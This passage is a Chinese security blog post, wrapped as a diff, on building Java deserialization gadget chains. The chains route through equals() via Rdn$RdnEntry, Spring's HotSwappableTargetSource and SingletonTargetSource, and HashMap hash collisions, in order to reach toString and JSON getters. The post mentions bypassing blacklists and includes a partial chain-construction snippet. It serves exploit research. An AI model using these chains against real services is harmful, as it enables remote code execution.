@@ -1,0 +1,864 @@
+
+
+<!DOCTYPE html>
+<html lang="zh-CN" data-default-color-scheme=auto>
+
+
+
+<head>
+  <meta charset="UTF-8">
+  <link rel="apple-touch-icon" sizes="76x76" href="/img/fluid.png">
+  <link rel="icon" href="/img/fluid.png">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=5.0, shrink-to-fit=no">
+  <meta http-equiv="x-ua-compatible" content="ie=edge">
+  
+  <meta name="theme-color" content="#2f4154">
+  <meta name="author" content="unam4">
+  <meta name="keywords" content="">
+  
+    <meta name="description" content="前言​    web-chains群里讨论了一下equals，众所周知，我们在构造利用链，想走equals，无非就是想走到tostring后，触发json的getter。   大哥直接给出了具体实现方法。这里也是撑这次回顾和总结一次java中的equals。 0x01  javax.naming.ldap.Rdn$RdnEntry (原生,不继承ser)​		在ysomap，wh1t3P1g给出这">
+<meta property="og:type" content="article">
+<meta property="og:title" content="java_gaget_flow">
+<meta property="og:url" content="https://unam4.github.io/2025/12/06/java-gaget-flow/index.html">
+<meta property="og:site_name" content="unam4">
+<meta property="og:description" content="前言​    web-chains群里讨论了一下equals，众所周知，我们在构造利用链，想走equals，无非就是想走到tostring后，触发json的getter。   大哥直接给出了具体实现方法。这里也是撑这次回顾和总结一次java中的equals。 0x01  javax.naming.ldap.Rdn$RdnEntry (原生,不继承ser)​		在ysomap，wh1t3P1g给出这">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://unam4.github.io/2025/12/06/java-gaget-flow/image-20250115094757153.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/06/java-gaget-flow/image-20250115095019007.png">
+<meta property="article:published_time" content="2025-12-06T11:43:02.000Z">
+<meta property="article:modified_time" content="2025-12-06T11:44:09.405Z">
+<meta property="article:author" content="unam4">
+<meta property="article:tag" content="java-gadget">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="https://unam4.github.io/2025/12/06/java-gaget-flow/image-20250115094757153.png">
+  
+  
+    <meta name="referrer" content="no-referrer-when-downgrade">
+  
+  
+  <title>java_gaget_flow - unam4</title>
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/twitter-bootstrap/4.6.1/css/bootstrap.min.css" />
+
+
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/github-markdown-css/4.0.0/github-markdown.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/hint.css/2.7.0/hint.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/fancybox/3.5.7/jquery.fancybox.min.css" />
+
+
+
+<!-- 主题依赖的图标库，不要自行修改 -->
+<!-- Do not modify the link that theme dependent icons -->
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1749284_hj8rtnfg7um.css">
+
+
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1736178_lbnruvf0jn.css">
+
+
+<link  rel="stylesheet" href="/css/main.css" />
+
+
+  <link id="highlight-css" rel="stylesheet" href="/css/highlight.css" />
+  
+    <link id="highlight-css-dark" rel="stylesheet" href="/css/highlight-dark.css" />
+  
+
+
+
+
+  <script id="fluid-configs">
+    var Fluid = window.Fluid || {};
+    Fluid.ctx = Object.assign({}, Fluid.ctx)
+    var CONFIG = {"hostname":"unam4.github.io","root":"/","version":"1.9.6","typing":{"enable":true,"typeSpeed":70,"cursorChar":"_","loop":false,"scope":[]},"anchorjs":{"enable":true,"element":"h1,h2,h3,h4,h5,h6","placement":"left","visible":"hover","icon":""},"progressbar":{"enable":true,"height_px":3,"color":"#29d","options":{"showSpinner":false,"trickleSpeed":100}},"code_language":{"enable":true,"default":"TEXT"},"copy_btn":true,"image_caption":{"enable":true},"image_zoom":{"enable":true,"img_url_replace":["",""]},"toc":{"enable":true,"placement":"right","headingSelector":"h1,h2,h3,h4,h5,h6","collapseDepth":0},"lazyload":{"enable":true,"loading_img":"/img/loading.gif","onlypost":false,"offset_factor":2},"web_analytics":{"enable":false,"follow_dnt":true,"baidu":null,"google":{"measurement_id":null},"tencent":{"sid":null,"cid":null},"woyaola":null,"cnzz":null,"leancloud":{"app_id":null,"app_key":null,"server_url":null,"path":"window.location.pathname","ignore_local":false}},"search_path":"/local-search.xml","include_content_in_search":true};
+
+    if (CONFIG.web_analytics.follow_dnt) {
+      var dntVal = navigator.doNotTrack || window.doNotTrack || navigator.msDoNotTrack;
+      Fluid.ctx.dnt = dntVal && (dntVal.startsWith('1') || dntVal.startsWith('yes') || dntVal.startsWith('on'));
+    }
+  </script>
+  <script  src="/js/utils.js" ></script>
+  <script  src="/js/color-schema.js" ></script>
+  
+
+
+  
+<meta name="generator" content="Hexo 7.0.0"></head>
+
+
+<body>
+  
+
+  <header>
+    
+
+<div class="header-inner" style="height: 70vh;">
+  <nav id="navbar" class="navbar fixed-top  navbar-expand-lg navbar-dark scrolling-navbar">
+  <div class="container">
+    <a class="navbar-brand" href="/">
+      <strong>unam4&#39;s Blog</strong>
+    </a>
+
+    <button id="navbar-toggler-btn" class="navbar-toggler" type="button" data-toggle="collapse"
+            data-target="#navbarSupportedContent"
+            aria-controls="navbarSupportedContent" aria-expanded="false" aria-label="Toggle navigation">
+      <div class="animated-icon"><span></span><span></span><span></span></div>
+    </button>
+
+    <!-- Collapsible content -->
+    <div class="collapse navbar-collapse" id="navbarSupportedContent">
+      <ul class="navbar-nav ml-auto text-center">
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/" target="_self">
+                <i class="iconfont icon-home-fill"></i>
+                <span>首页</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/archives/" target="_self">
+                <i class="iconfont icon-archive-fill"></i>
+                <span>归档</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/categories/" target="_self">
+                <i class="iconfont icon-category-fill"></i>
+                <span>分类</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/tags/" target="_self">
+                <i class="iconfont icon-tags-fill"></i>
+                <span>标签</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/about/" target="_self">
+                <i class="iconfont icon-user-fill"></i>
+                <span>关于</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/links/" target="_self">
+                <i class="iconfont icon-link-fill"></i>
+                <span>友链</span>
+              </a>
+            </li>
+          
+        
+        
+          <li class="nav-item" id="search-btn">
+            <a class="nav-link" target="_self" href="javascript:;" data-toggle="modal" data-target="#modalSearch" aria-label="Search">
+              <i class="iconfont icon-search"></i>
+            </a>
+          </li>
+          
+        
+        
+          <li class="nav-item" id="color-toggle-btn">
+            <a class="nav-link" target="_self" href="javascript:;" aria-label="Color Toggle">
+              <i class="iconfont icon-dark" id="color-toggle-icon"></i>
+            </a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+</nav>
+
+  
+
+<div id="banner" class="banner" parallax=true
+     style="background: url('/img/01.png') no-repeat center center; background-size: cover;">
+  <div class="full-bg-img">
+    <div class="mask flex-center" style="background-color: rgba(0, 0, 0, 0.3)">
+      <div class="banner-text text-center fade-in-up">
+        <div class="h2">
+          
+            <span id="subtitle" data-typed-text="java_gaget_flow"></span>
+          
+        </div>
+
+        
+          
+  <div class="mt-3">
+    
+    
+      <span class="post-meta">
+        <i class="iconfont icon-date-fill" aria-hidden="true"></i>
+        <time datetime="2025-12-06 19:43" pubdate>
+          2025年12月6日 晚上
+        </time>
+      </span>
+    
+  </div>
+
+  <div class="mt-1">
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-chart"></i>
+        
+          1.5k 字
+        
+      </span>
+    
+
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-clock-fill"></i>
+        
+        
+        
+          13 分钟
+        
+      </span>
+    
+
+    
+    
+  </div>
+
+
+        
+      </div>
+
+      
+    </div>
+  </div>
+</div>
+
+</div>
+
+  </header>
+
+  <main>
+    
+      
+
+<div class="container-fluid nopadding-x">
+  <div class="row nomargin-x">
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+
+    </div>
+
+    <div class="col-lg-8 nopadding-x-md">
+      <div class="container nopadding-x-md" id="board-ctn">
+        <div id="board">
+          <article class="post-content mx-auto">
+            <h1 id="seo-header">java_gaget_flow</h1>
+            
+            
+              <div class="markdown-body">
+                
+                <h3 id="前言"><a href="#前言" class="headerlink" title="前言"></a>前言</h3><p>​ web-chains群里讨论了一下equals，众所周知，我们在构造利用链，想走equals，无非就是想走到tostring后，触发json的getter。</p>
+<p><img src="/2025/12/06/java-gaget-flow/image-20250115094757153.png" srcset="/img/loading.gif" lazyload alt="image-20250115094757153"></p>
+<p><img src="/2025/12/06/java-gaget-flow/image-20250115095019007.png" srcset="/img/loading.gif" lazyload alt="image-20250115095019007"></p>
+<p>大哥直接给出了具体实现方法。这里也是撑这次回顾和总结一次java中的equals。</p>
+<h3 id="0x01-javax-naming-ldap-Rdn-RdnEntry-原生-不继承ser"><a href="#0x01-javax-naming-ldap-Rdn-RdnEntry-原生-不继承ser" class="headerlink" title="0x01 javax.naming.ldap.Rdn$RdnEntry (原生,不继承ser)"></a>0x01 javax.naming.ldap.Rdn$RdnEntry (原生,不继承ser)</h3><p>​ 在ysomap，wh1t3P1g给出这样一个构造。使其可以调用<strong>Object1.equals.Object2</strong>.</p>
+<p>javax.naming.ldap.Rdn.RdnEntry</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">private</span> <span class="hljs-keyword">static</span> <span class="hljs-keyword">class</span> <span class="hljs-title class_">RdnEntry</span> <span class="hljs-keyword">implements</span> <span class="hljs-title class_">Comparable</span>&lt;RdnEntry&gt; &#123;<br>    <span class="hljs-keyword">private</span> String type;<br>    <span class="hljs-keyword">private</span> Object value;<br><br>    <span class="hljs-comment">// If non-null, a cannonical representation of the value suitable</span><br>    <span class="hljs-comment">// for comparison using String.compareTo()</span><br>    <span class="hljs-keyword">private</span> <span class="hljs-type">String</span> <span class="hljs-variable">comparable</span> <span class="hljs-operator">=</span> <span class="hljs-literal">null</span>;<br><br>    <span class="hljs-type">String</span> <span class="hljs-title function_">getType</span><span class="hljs-params">()</span> &#123;<br>        <span class="hljs-keyword">return</span> type;<br>    &#125;<br><br>    <span class="hljs-type">Object</span> <span class="hljs-title function_">getValue</span><span class="hljs-params">()</span> &#123;<br>        <span class="hljs-keyword">return</span> value;<br>    &#125;<br><br>    <span class="hljs-keyword">public</span> <span class="hljs-type">int</span> <span class="hljs-title function_">compareTo</span><span class="hljs-params">(RdnEntry that)</span> &#123;<br>        <span class="hljs-type">int</span> <span class="hljs-variable">diff</span> <span class="hljs-operator">=</span> type.compareToIgnoreCase(that.type);<br>        <span class="hljs-keyword">if</span> (diff != <span class="hljs-number">0</span>) &#123;<br>            <span class="hljs-keyword">return</span> diff;<br>        &#125;<br>        <span class="hljs-keyword">if</span> (value.equals(that.value)) &#123;     <span class="hljs-comment">// try shortcut</span><br>            <span class="hljs-keyword">return</span> <span class="hljs-number">0</span>;<br>        &#125;<br>        <span class="hljs-keyword">return</span> getValueComparable().compareTo(<br>                    that.getValueComparable());<br>    &#125;<br></code></pre></td></tr></table></figure>
+
+<p>一切都非常巧妙，在调用compareTo的时候会进行触发。哪有什么头来触发compareTo了。wh1t3P1g师傅给出的的是TreeSet，RdnEntry也不继承ser接口，这个source主要是用在hessian中，hessian可以反序列化不继承ser接口的类，但是不能还原transient和static修饰的fied，这样就导致template sink (_tfactory 无法赋值)，LdapAttribute(rdn的这个类实现fied是transient)，但是直接利用SignedObject走原生就好了，不做展开了。</p>
+<p>在hessian反序列化中，当我们还原的对象是list回使用这个类进行处理。</p>
+<p>com.caucho.hessian.io.CollectionDeserializer#readLengthList</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">Object</span> <span class="hljs-title function_">readLengthList</span><span class="hljs-params">(AbstractHessianInput in, <span class="hljs-type">int</span> length)</span><br>  <span class="hljs-keyword">throws</span> IOException<br>&#123;<br>  <span class="hljs-type">Collection</span> <span class="hljs-variable">list</span> <span class="hljs-operator">=</span> createList();<br><br>  in.addRef(list);<br><br>  <span class="hljs-keyword">for</span> (; length &gt; <span class="hljs-number">0</span>; length--)<br>    list.add(in.readObject());<br><br>  <span class="hljs-keyword">return</span> list;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>在treeset中add会调用map的put方法，我们知道在treemap中，get，put都会触发compare&#x2F;compareTo</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br></pre></td><td class="code"><pre><code class="hljs java">    <span class="hljs-keyword">public</span> <span class="hljs-type">boolean</span> <span class="hljs-title function_">add</span><span class="hljs-params">(E e)</span> &#123;<br>        <span class="hljs-keyword">return</span> m.put(e, PRESENT)==<span class="hljs-literal">null</span>;<br>    &#125;<br>java.util.TreeMap#put<br>   <span class="hljs-keyword">public</span> <span class="hljs-type">V</span> <span class="hljs-title function_">put</span><span class="hljs-params">(K key, V value)</span> &#123;<br>  ···<br>        <span class="hljs-type">Comparator</span>&lt;? <span class="hljs-built_in">super</span> K&gt; <span class="hljs-variable">cpr</span> <span class="hljs-operator">=</span> comparator;<br>        <span class="hljs-keyword">if</span> (cpr != <span class="hljs-literal">null</span>) &#123;<br>            <span class="hljs-keyword">do</span> &#123;<br>                parent = t;<br>                cmp = cpr.compare(key, t.key);<br>                <span class="hljs-keyword">if</span> (cmp &lt; <span class="hljs-number">0</span>)<br>                    t = t.left;<br>                <span class="hljs-keyword">else</span> <span class="hljs-keyword">if</span> (cmp &gt; <span class="hljs-number">0</span>)<br>                    t = t.right;<br>                <span class="hljs-keyword">else</span><br>                    <span class="hljs-keyword">return</span> t.setValue(value);<br>            &#125; <span class="hljs-keyword">while</span> (t != <span class="hljs-literal">null</span>);<br>        &#125;<br>        <span class="hljs-keyword">else</span> &#123;<br>            <span class="hljs-keyword">if</span> (key == <span class="hljs-literal">null</span>)<br>                <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">NullPointerException</span>();<br>            <span class="hljs-meta">@SuppressWarnings(&quot;unchecked&quot;)</span><br>                <span class="hljs-type">Comparable</span>&lt;? <span class="hljs-built_in">super</span> K&gt; <span class="hljs-variable">k</span> <span class="hljs-operator">=</span> (Comparable&lt;? <span class="hljs-built_in">super</span> K&gt;) key;<br>            <span class="hljs-keyword">do</span> &#123;<br>                parent = t;<br>                cmp = k.compareTo(t.key);<br>                <span class="hljs-keyword">if</span> (cmp &lt; <span class="hljs-number">0</span>)<br>                    t = t.left;<br>                <span class="hljs-keyword">else</span> <span class="hljs-keyword">if</span> (cmp &gt; <span class="hljs-number">0</span>)<br>                    t = t.right;<br>                <span class="hljs-keyword">else</span><br>                    <span class="hljs-keyword">return</span> t.setValue(value);<br>            &#125; <span class="hljs-keyword">while</span> (t != <span class="hljs-literal">null</span>);<br>        &#125;<br>  ···<br>    <br></code></pre></td></tr></table></figure>
+
+<p>这样就接上了Rdn$RdnEntry，完成了任意对象去equals任意对象。一切都很巧妙，后续就是直接xsting的quals来触发tostring。</p>
+<p>但是这样不够完美，我们肯定期望是能在原生序列化能使用的。在大手子研究下就出现了spring的HotSwappabletostring来使用。</p>
+<h3 id="0x02-HotSwappabletostring-spring下"><a href="#0x02-HotSwappabletostring-spring下" class="headerlink" title="0x02 HotSwappabletostring (spring下)"></a>0x02 HotSwappabletostring (spring下)</h3><p>org.springframework.aop.target.HotSwappableTargetSource</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><code class="hljs java">    <span class="hljs-keyword">private</span> Object target;<br><br><span class="hljs-keyword">public</span> <span class="hljs-type">boolean</span> <span class="hljs-title function_">equals</span><span class="hljs-params">(Object other)</span> &#123;<br>    <span class="hljs-keyword">return</span> <span class="hljs-built_in">this</span> == other || other <span class="hljs-keyword">instanceof</span> HotSwappableTargetSource &amp;&amp; <span class="hljs-built_in">this</span>.target.equals(((HotSwappableTargetSource)other).target);<br>&#125;<br><br><span class="hljs-keyword">public</span> <span class="hljs-type">int</span> <span class="hljs-title function_">hashCode</span><span class="hljs-params">()</span> &#123;<br>    <span class="hljs-keyword">return</span> HotSwappableTargetSource.class.hashCode();<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>这个类的equals方法，也是可以调用<strong>Object1.equals.Object2</strong>。逆天的时候这个类的hashCode是固定HotSwappableTargetSource.class.hashCode()。也就是我们map的equals来触发HotSwappableTargetSource#equals进而调用任意类<strong>Object1.equals.Object2</strong>，因为map只有在两个Entry的key相等的情况下，才会调用equals方法。一切都是非常巧妙。</p>
+<p>java.util.HashMap#putVal</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs java">    <span class="hljs-keyword">final</span> <span class="hljs-type">V</span> <span class="hljs-title function_">putVal</span><span class="hljs-params">(<span class="hljs-type">int</span> hash, K key, V value, <span class="hljs-type">boolean</span> onlyIfAbsent,</span><br><span class="hljs-params">...</span><br><span class="hljs-params">   <span class="hljs-keyword">if</span> (p.hash == hash &amp;&amp;</span><br><span class="hljs-params">                ((k = p.key)</span> == key || (key != <span class="hljs-literal">null</span> &amp;&amp; key.equals(k))))<br>...<br></code></pre></td></tr></table></figure>
+
+<p>所以 能继续挖吗？</p>
+<p>我们来看看 org.springframework.aop.target.SingletonTargetSource</p>
+<h3 id="0x03-SingletonTargetSource-spring下"><a href="#0x03-SingletonTargetSource-spring下" class="headerlink" title="0x03 SingletonTargetSource (spring下)"></a>0x03 SingletonTargetSource (spring下)</h3><p>org.springframework.aop.target.SingletonTargetSource</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">private</span> <span class="hljs-keyword">final</span> Object target;<br>   <span class="hljs-keyword">public</span> <span class="hljs-type">boolean</span> <span class="hljs-title function_">equals</span><span class="hljs-params">(Object other)</span> &#123;<br>       <span class="hljs-keyword">if</span> (<span class="hljs-built_in">this</span> == other) &#123;<br>           <span class="hljs-keyword">return</span> <span class="hljs-literal">true</span>;<br>       &#125; <span class="hljs-keyword">else</span> <span class="hljs-keyword">if</span> (!(other <span class="hljs-keyword">instanceof</span> SingletonTargetSource)) &#123;<br>           <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>       &#125; <span class="hljs-keyword">else</span> &#123;<br>           <span class="hljs-type">SingletonTargetSource</span> <span class="hljs-variable">otherTargetSource</span> <span class="hljs-operator">=</span> (SingletonTargetSource)other;<br>           <span class="hljs-keyword">return</span> <span class="hljs-built_in">this</span>.target.equals(otherTargetSource.target);<br>       &#125;<br>   &#125;<br><br>   <span class="hljs-keyword">public</span> <span class="hljs-type">int</span> <span class="hljs-title function_">hashCode</span><span class="hljs-params">()</span> &#123;<br>       <span class="hljs-keyword">return</span> <span class="hljs-built_in">this</span>.target.hashCode();<br>   &#125;<br></code></pre></td></tr></table></figure>
+
+<p>这个类的equals方法，也是可以调用<strong>Object1.equals.Object2</strong>,但是他的hashCode会调用我们想传入调用类的hashcode。</p>
+<p>也就是我们只要想办法把两个类的hashCode搞成等，就可以调用到SingletonTargetSource的equals，是不是觉得麻烦，多余，确实，但是能绕黑名单。</p>
+<p>那怎么才能把两个类的hashCode搞成相等，这就要搞出大哥的绝活，利用”zZ”和“yy”的hashcode是一样的来构造了。</p>
+<h3 id="0x04-Map类"><a href="#0x04-Map类" class="headerlink" title="0x04 Map类"></a>0x04 Map类</h3><p>java.util.AbstractMap#hashCode</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-comment">/**</span><br><span class="hljs-comment"> * Returns the hash code value for this map.  The hash code of a map is</span><br><span class="hljs-comment"> * defined to be the sum of the hash codes of each entry in the map&#x27;s</span><br><span class="hljs-comment"> * &lt;tt&gt;entrySet()&lt;/tt&gt; view.  This ensures that &lt;tt&gt;m1.equals(m2)&lt;/tt&gt;</span><br><span class="hljs-comment"> * implies that &lt;tt&gt;m1.hashCode()==m2.hashCode()&lt;/tt&gt; for any two maps</span><br><span class="hljs-comment"> * &lt;tt&gt;m1&lt;/tt&gt; and &lt;tt&gt;m2&lt;/tt&gt;, as required by the general contract of</span><br><span class="hljs-comment"> * &#123;<span class="hljs-doctag">@link</span> Object#hashCode&#125;.</span><br><span class="hljs-comment"> *</span><br><span class="hljs-comment"> * <span class="hljs-doctag">@implSpec</span></span><br><span class="hljs-comment"> * This implementation iterates over &lt;tt&gt;entrySet()&lt;/tt&gt;, calling</span><br><span class="hljs-comment"> * &#123;<span class="hljs-doctag">@link</span> Map.Entry#hashCode hashCode()&#125; on each element (entry) in the</span><br><span class="hljs-comment"> * set, and adding up the results.</span><br><span class="hljs-comment"> *</span><br><span class="hljs-comment"> * <span class="hljs-doctag">@return</span> the hash code value for this map</span><br><span class="hljs-comment"> * <span class="hljs-doctag">@see</span> Map.Entry#hashCode()</span><br><span class="hljs-comment"> * <span class="hljs-doctag">@see</span> Object#equals(Object)</span><br><span class="hljs-comment"> * <span class="hljs-doctag">@see</span> Set#equals(Object)</span><br><span class="hljs-comment"> */</span><br><span class="hljs-keyword">public</span> <span class="hljs-type">int</span> <span class="hljs-title function_">hashCode</span><span class="hljs-params">()</span> &#123;<br>    <span class="hljs-type">int</span> <span class="hljs-variable">h</span> <span class="hljs-operator">=</span> <span class="hljs-number">0</span>;<br>    <span class="hljs-type">Iterator</span>&lt;Entry&lt;K,V&gt;&gt; <span class="hljs-variable">i</span> <span class="hljs-operator">=</span> entrySet().iterator();<br>    <span class="hljs-keyword">while</span> (i.hasNext())<br>        h += i.next().hashCode();<br>    <span class="hljs-keyword">return</span> h;<br>&#125;<br><br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">final</span> <span class="hljs-type">int</span> <span class="hljs-title function_">hashCode</span><span class="hljs-params">()</span> &#123;<br>        <span class="hljs-keyword">return</span> Objects.hashCode(key) ^ Objects.hashCode(value);<br>    &#125;<br></code></pre></td></tr></table></figure>
+
+<p>根据注解可以发现对map进行hashcode的时候会调用这个进行迭代后相加。看了下，基本map类型的hashcode，都是分别对key，vualue进行hashcode计算进行按位异或操作。</p>
+<p>我们知道”zZ”和”yy” 的hash一样的，具体原理如下。</p>
+<p>String 类型HashCode</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">int</span> <span class="hljs-title function_">hashCode</span><span class="hljs-params">()</span> &#123;<br>        <span class="hljs-type">int</span> <span class="hljs-variable">h</span> <span class="hljs-operator">=</span> hash; <span class="hljs-comment">// hash默认值为0</span><br>        <span class="hljs-type">int</span> <span class="hljs-variable">len</span> <span class="hljs-operator">=</span> count;<span class="hljs-comment">// count是字符串的长度</span><br>        <span class="hljs-keyword">if</span> (h == <span class="hljs-number">0</span> &amp;&amp; len &gt; <span class="hljs-number">0</span>) &#123;<br>            <span class="hljs-type">int</span> <span class="hljs-variable">off</span> <span class="hljs-operator">=</span> offset; <span class="hljs-comment">// offset 是作为String操作时作为下标使用的</span><br>            <span class="hljs-type">char</span> <span class="hljs-variable">val</span>[] <span class="hljs-operator">=</span> value;<span class="hljs-comment">// value 是字符串分割成一个字符数组</span><br>            <span class="hljs-keyword">for</span> (<span class="hljs-type">int</span> <span class="hljs-variable">i</span> <span class="hljs-operator">=</span> <span class="hljs-number">0</span>; i &lt; len; i++) &#123;<br>                h = <span class="hljs-number">31</span> * h + val[off++]; <span class="hljs-comment">// 这里是Hash算法体现处，</span><br>                                            <span class="hljs-comment">// 可以看到H是一个哈希值，每次是将上次一算出的hash值乘以31</span><br>                                            <span class="hljs-comment">// 然后再加上当前字符编码值，由于这里使用的是int肯定会有一个上限，当字符长时产生的数值过大int放不下时会进行截取，一旦截取HashCode的正确性就无法保证了，所以这点可以推断出HashCode存在不相同字符拥有相同HashCode。</span><br>            &#125;<br>            hash = h;<br>        &#125;<br>        <span class="hljs-keyword">return</span> h;<br>    &#125;<br></code></pre></td></tr></table></figure>
+
+<p>常用的就有”zZ”和”yy”, “ABCDEa123abc” 和 “ABCDFB123abc” , “重地”和”通话”.他们的hash值是一样的，非常有意思。</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-type">XString</span> <span class="hljs-variable">xstring</span><span class="hljs-operator">=</span><span class="hljs-keyword">new</span> <span class="hljs-title class_">XString</span>(<span class="hljs-string">&quot;&quot;</span>);<br> <span class="hljs-type">HashMap</span> <span class="hljs-variable">hashMap1</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>();<br> <span class="hljs-type">HashMap</span> <span class="hljs-variable">hashMap2</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>();<br><br> hashMap1.put(<span class="hljs-string">&quot;通话&quot;</span>,xstring);<br> hashMap1.put(<span class="hljs-string">&quot;重地&quot;</span>,node);<br><br> hashMap2.put(<span class="hljs-string">&quot;重地&quot;</span>,xstring);<br> hashMap2.put(<span class="hljs-string">&quot;通话&quot;</span>,node);<br></code></pre></td></tr></table></figure>
+
+<p>所以通过这样的构造我们就能是hashMap1的hash值和hashMap2的hash值相等，进而触发AbstractMap#equals.</p>
+<p>java.util.AbstractMap#equals</p>
